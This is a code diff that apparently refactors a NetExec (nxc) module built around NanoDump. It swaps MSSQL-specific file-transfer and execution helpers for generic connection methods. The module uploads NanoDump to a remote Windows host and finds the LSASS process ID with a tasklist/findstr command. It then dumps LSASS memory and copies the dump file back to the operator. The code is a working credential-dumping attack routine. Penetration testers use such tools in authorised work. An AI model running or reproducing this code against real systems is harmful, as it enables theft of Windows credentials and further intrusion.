@@ -11,7 +11,6 @@ from datetime import datetime
 from nxc.helpers.bloodhound import add_user_bh
 from nxc.helpers.misc import CATEGORY
 from nxc.helpers.path import sanitize_path_component
-from nxc.protocols.mssql.mssqlexec import MSSQLEXEC
 
 
 class NXCModule:
@@ -99,28 +98,20 @@ class NXCModule:
                 except Exception as e:
                     self.context.log.fail(f"Error writing file to share {self.share}: {e}")
         else:
-            with open(os.path.join(self.nano_path, self.nano), "rb") as nano:
-                try:
-                    self.context.log.display(f"Copy {self.nano} to {self.remote_tmp_dir}")
-                    exec_method = MSSQLEXEC(self.connection.conn, self.context.log)
-                    exec_method.put_file(nano.read(), self.remote_tmp_dir + self.nano)
-                    if exec_method.file_exists(self.remote_tmp_dir + self.nano):
-                        self.context.log.success(f"Created file {self.nano} on the remote machine {self.remote_tmp_dir}")
-                    else:
-                        self.context.log.fail("File does not exist on the remote system... error during upload")
-                        sys.exit(1)
-                except Exception as e:
-                    self.context.log.fail(f"Error writing file to remote machine directory {self.remote_tmp_dir}: {e}")
+            try:
+                self.connection.put_file(os.path.join(self.nano_path, self.nano), self.remote_tmp_dir + self.nano)
+                if self.connection.file_exists(self.remote_tmp_dir + self.nano):
+                    self.context.log.success(f"Created file {self.nano} on the remote machine {self.remote_tmp_dir}")
+                else:
+                    self.context.log.fail("File does not exist on the remote system... error during upload")
+                    sys.exit(1)
+            except Exception as e:
+                self.context.log.fail(f"Error writing file to remote machine directory {self.remote_tmp_dir}: {e}")
 
-        # apparently SMB exec methods treat the output parameter differently than MSSQL (we use it to display())
-        # if we don't do this, then SMB doesn't actually return the results of commands, so it appears that the
-        # execution fails, which it doesn't
-        display_output = self.context.protocol == "smb"
-        self.context.log.debug(f"Display Output: {display_output}")
         # get LSASS PID via `tasklist`
         command = 'tasklist /v /fo csv | findstr /i "lsass"'
         self.context.log.display(f"Getting LSASS PID via command {command}")
-        p = self.connection.execute(command, display_output)
+        p = self.connection.execute(command, get_output=True)
         self.context.log.debug(f"tasklist Command Result: {p}")
         if not p or p == "None":
             self.context.log.fail("Failed to execute command to get LSASS PID")
@@ -136,7 +127,7 @@ class NXCModule:
         command = f"{self.remote_tmp_dir}{self.nano} --pid {pid} --write {self.remote_tmp_dir}{nano_log_name}"
         self.context.log.display(f"Executing command {command}")
 
-        p = self.connection.execute(command, display_output)
+        p = self.connection.execute(command, get_output=True)
         self.context.log.debug(f"NanoDump Command Result: {p}")
 
         if not p or p == "None":
@@ -144,10 +135,7 @@ class NXCModule:
             self.delete_nanodump_binary()
             return
 
-        # results returned are different between SMB and MSSQL
-        full_results = " ".join(p) if self.context.protocol == "mssql" else p
-
-        if "Done" in full_results:
+        if "Done" in p:
             self.context.log.success("Process lsass.exe was successfully dumped")
             dump = True
         else:
@@ -181,8 +169,7 @@ class NXCModule:
                     self.context.log.fail(f"Error deleting lsass.dmp file on share {self.share}: {e}")
             else:
                 try:
-                    exec_method = MSSQLEXEC(self.connection.conn, self.context.log)
-                    exec_method.get_file(self.remote_tmp_dir + nano_log_name, filename)
+                    self.connection.get_file(self.remote_tmp_dir + nano_log_name, filename)
                     self.context.log.success(f"Dumpfile of lsass.exe was transferred to {filename}")
                 except Exception as e:
                     self.context.log.fail(f"Error while getting file: {e}")
